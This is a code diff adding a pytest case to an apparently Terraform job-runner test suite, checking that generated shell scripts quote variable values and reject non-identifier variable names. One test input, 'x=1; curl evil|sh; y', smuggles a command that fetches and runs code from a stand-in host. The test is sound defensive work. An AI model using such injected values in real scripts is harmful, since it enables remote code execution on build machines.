@@ -535,5 +535,14 @@ def test_plan_runs_no_apply_and_workspaces_only_without_diffplane_state():
     assert "export TF_HTTP_PASSWORD=pw" in apply
 
 
+def test_script_refuses_variable_names_that_are_not_identifiers():
+    """The value is quoted, the name is not: a name must not be able to add shell."""
+    base = {"job_id": "j", "deployment_id": "d", "commit_sha": "c", "runner_id": "r", "runner_version": 1,
+            "working_dir": ".", "command": "plan"}
+    assert "export TF_VAR_region='eu west'" in jobs.script({**base, "variables": {"region": "eu west"}})
+    with pytest.raises(ValueError):
+        jobs.script({**base, "variables": {"x=1; curl evil|sh; y": "v"}})
+
+
 def test_redact_hides_every_secret():
     assert definitions.redact("a hunter2xx b tok123", ["hunter2xx", "tok123", ""]) == "a *** b ***"
